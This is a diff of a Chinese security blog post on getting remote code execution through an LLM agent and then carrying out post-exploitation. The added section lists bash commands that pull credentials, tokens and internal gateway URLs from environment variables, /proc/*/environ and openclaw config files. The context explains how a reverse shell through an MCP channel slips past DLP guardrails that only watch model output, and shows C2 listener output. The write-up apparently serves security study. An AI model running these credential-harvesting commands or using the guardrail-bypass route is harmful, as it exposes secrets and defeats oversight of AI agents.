@@ -28,9 +28,10 @@
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://cdn.jsdelivr.net/gh/l61150643-eng/image-bed1@master/clash/202612022023689.png">
 <meta property="article:published_time" content="2026-12-02T13:56:27.000Z">
-<meta property="article:modified_time" content="2026-12-02T14:05:17.876Z">
+<meta property="article:modified_time" content="2026-12-03T08:38:36.082Z">
 <meta property="article:author" content="Lotus">
 <meta property="article:tag" content="后渗透">
+<meta property="article:tag" content="大模型黑盒RCE">
 <meta name="twitter:card" content="summary_large_image">
 <meta name="twitter:image" content="https://cdn.jsdelivr.net/gh/l61150643-eng/image-bed1@master/clash/202612022023689.png">
   
@@ -229,7 +230,7 @@
       <span class="post-meta mr-2">
         <i class="iconfont icon-chart"></i>
         
-          6.9k 字
+          8.6k 字
         
       </span>
     
@@ -240,7 +241,7 @@
         
         
         
-          58 分钟
+          72 分钟
         
       </span>
     
@@ -291,6 +292,29 @@
 <blockquote>
 <p>让模型把敏感信息打印出来，Burp 能收到但被 DLP 拦；而通过 MCP 通道反弹 shell，流量是恶意程序自己的 TCP 连接，根本不经过模型输出流，DLP 看不到</p>
 <p>护栏监控的是”模型的嘴”，不是”环境的网”。 只要执行环境有出网能力，绕开文本层监控就不难。</p>
+</blockquote>
+<blockquote>
+<p>敏感信息：</p>
+<ol>
+<li><p>读env</p>
+ <figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-comment"># 1. 当前 shell 的环境变量（agent 拿到的 shell 继承的环境）</span><br><span class="hljs-built_in">env</span><br><span class="hljs-built_in">printenv</span><br><br><span class="hljs-comment"># 2. 只过滤有价值的（地址类 + 凭据类）</span><br><span class="hljs-built_in">env</span> | grep -Ei <span class="hljs-string">&#x27;url|host|addr|endpoint|base|proxy|relay|token|key|secret|pass|admin&#x27;</span><br><br><span class="hljs-comment"># 3. 主进程的环境变量——比 env 更可靠</span><br><span class="hljs-comment">#    平台注入的配置常常只在主进程 env 里，不一定传给工具 shell</span><br><span class="hljs-built_in">tr</span> <span class="hljs-string">&#x27;\0&#x27;</span> <span class="hljs-string">&#x27;\n&#x27;</span> &lt; /proc/1/environ<br><br><span class="hljs-comment"># 4. 先看清进程结构，再按 pid 取</span><br>ps -ef<br><span class="hljs-built_in">tr</span> <span class="hljs-string">&#x27;\0&#x27;</span> <span class="hljs-string">&#x27;\n&#x27;</span> &lt; /proc/&lt;pid&gt;/environ | grep -Ei <span class="hljs-string">&#x27;openclaw|url|token|key&#x27;</span><br><br><span class="hljs-comment"># 5. 启动命令本身就是线索（常带 --config 路径）</span><br><span class="hljs-built_in">cat</span> /proc/1/cmdline | <span class="hljs-built_in">tr</span> <span class="hljs-string">&#x27;\0&#x27;</span> <span class="hljs-string">&#x27; &#x27;</span><br></code></pre></td></tr></table></figure>
+
+<p> <strong>不是只跑 <code>env</code>，而是读主进程的 <code>/proc/&lt;pid&gt;/environ</code></strong>。容器里应用以服务方式启动时，密钥和内部地址往往挂在那里，而工具 shell 里 <code>env</code> 是看不到的（或者只有一部分）。读 <code>/proc/*/environ</code> 需要同 uid 或 root——容器里以 root 跑就都能读。</p>
+</li>
+<li><p>找openclaw 配置<br> 官方文档给出的默认位置和命令：</p>
+ <figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-comment"># 1. 最干净的方式：程序自己告诉你当前生效的配置路径</span><br>openclaw config file<br>	<br><span class="hljs-comment"># 2. 默认配置（JSON5 格式，支持注释和尾逗号）</span><br><span class="hljs-built_in">cat</span> ~/.openclaw/openclaw.json<br>	<br><span class="hljs-comment"># 3. 自定义路径（环境变量覆盖时）</span><br><span class="hljs-built_in">echo</span> <span class="hljs-string">&quot;<span class="hljs-variable">$OPENCLAW_CONFIG_PATH</span>&quot;</span><br>	<br><span class="hljs-comment"># 4. 全局环境变量回退文件</span><br><span class="hljs-built_in">cat</span> ~/.openclaw/.env<br>	<br><span class="hljs-comment"># 5. workspace：skills、agent、prompts 都在这里</span><br><span class="hljs-comment">#    文章里&quot;删除 skills 和 agent&quot;删的就是这个目录下的东西</span><br><span class="hljs-built_in">ls</span> -la ~/.openclaw/workspace<br></code></pre></td></tr></table></figure>
+
+<p> 如果配置不在当前用户家目录（比如服务以别的账户运行），用搜索定位：</p>
+ <figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs bash">find / -maxdepth 5 -name <span class="hljs-string">&#x27;openclaw.json&#x27;</span> 2&gt;/dev/null<br>find / -maxdepth 4 -<span class="hljs-built_in">type</span> d -name <span class="hljs-string">&#x27;.openclaw&#x27;</span> 2&gt;/dev/null<br>	<br><span class="hljs-comment"># 看主进程的工作目录和启动参数，通常能反推出安装路径</span><br><span class="hljs-built_in">ls</span> -l /proc/1/cwd<br></code></pre></td></tr></table></figure>
+
+<p> 拿到配置后过滤关注字段：</p>
+ <figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">grep -Ei <span class="hljs-string">&#x27;url|host|endpoint|base|proxy|relay|port|token|key|secret&#x27;</span> ~/.openclaw/openclaw.json<br></code></pre></td></tr></table></figure>
+
+<p> 按文档，容易出内部地址的位置包括：<code>gateway</code> 段（<code>mode</code>、<code>port</code>、<code>bind</code>、<code>auth.token</code>）和模型提供商配置里的 <code>baseUrl</code> 一类字段；环境变量侧关注 <code>OPENCLAW_*</code>（比如 <code>OPENCLAW_GATEWAY_TOKEN</code>、<code>OPENCLAW_GATEWAY_PORT</code>、<code>OPENCLAW_CONFIG_PATH</code>）。网关默认监听 <code>127.0.0.1:18789</code>，控制台的 Config 页也在这个地址——这是文章”读配置拿到内部中转站地址”的落点。</p>
+</li>
+<li><p>“读 env 和 openclaw 配置文件获取内部配置地址”，落到命令就是：</p>
+ <figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">tr</span> <span class="hljs-string">&#x27;\0&#x27;</span> <span class="hljs-string">&#x27;\n&#x27;</span> &lt; /proc/1/environ | grep -Ei <span class="hljs-string">&#x27;url|relay|base|proxy&#x27;</span><br><span class="hljs-built_in">cat</span> ~/.openclaw/openclaw.json | grep -Ei <span class="hljs-string">&#x27;baseUrl|gateway|proxy&#x27;</span><br></code></pre></td></tr></table></figure></li>
+</ol>
 </blockquote>
 <p><strong>之后这篇文章就开始一步步探讨这条命令的来源。。。</strong></p>
 <p>先看恶意prompt</p>
@@ -384,7 +408,7 @@
 <li><p><strong>轻量隧道型</strong>：frp、chisel、stowaway、venom——严格说它们只做隧道&#x2F;端口转发，但常被当 C2 通道用</p>
 </li>
 <li><p><strong>自写</strong>：几十行 Go 就能实现最小版（连回 + 执行命令 + 回传）</p>
-<p>  下面就以go来做个小复现</p>
+<p>  后面会以go来做个小复现</p>
 </li>
 </ul>
 <h2 id="防御方怎么抓"><a href="#防御方怎么抓" class="headerlink" title="防御方怎么抓"></a>防御方怎么抓</h2><p>C2 流量故意做得像正常业务，检测靠行为特征而不是内容：</p>
@@ -415,7 +439,7 @@
 <figure class="highlight csharp"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs csharp">[<span class="hljs-meta">C2</span>] listening <span class="hljs-keyword">on</span> <span class="hljs-number">127.0</span><span class="hljs-number">.0</span><span class="hljs-number">.1</span>:<span class="hljs-number">4444</span><br>[<span class="hljs-meta">C2</span>] agent connected: <span class="hljs-number">127.0</span><span class="hljs-number">.0</span><span class="hljs-number">.1</span>:<span class="hljs-number">39049</span><br>lenovo<br>[<span class="hljs-meta">C2</span>] agent disconnected: <span class="hljs-number">127.0</span><span class="hljs-number">.0</span><span class="hljs-number">.1</span>:<span class="hljs-number">39049</span><br></code></pre></td></tr></table></figure>
 
 <p><img src="https://cdn.jsdelivr.net/gh/l61150643-eng/image-bed1@master/clash/202612022023689.png" srcset="/img/loading.gif" lazyload alt="image-20261202202320823"></p>
-<p>到这里应该就可以理解作者说的那个命令到底在干什么呢，就是攻击者自己电脑上做了监听，然后让被控机下载好恶意文件然后执行，回连攻击者，和反弹shell不同的是，这个回连是持续的</p>
+<p>到这里应该就可以理解作者说的那个命令到底在干什么呢，就是攻击者自己电脑上做了监听，然后让被控机下载好恶意文件然后执行，回连攻击者，和反弹shell不同的是，这个回连时持续的</p>
 <p><strong>之后就能拿到k8s终端管理权限</strong></p>
 <blockquote>
 <p>权限不是这条命令给的，是执行这条命令的那个环境本来就有的</p>
@@ -531,6 +555,8 @@
       <i class="iconfont icon-tags"></i>
       
         <a href="/tags/%E5%90%8E%E6%B8%97%E9%80%8F/" class="print-no-link">#后渗透</a>
+      
+        <a href="/tags/%E5%A4%A7%E6%A8%A1%E5%9E%8B%E9%BB%91%E7%9B%92RCE/" class="print-no-link">#大模型黑盒RCE</a>
       
     </div>
   
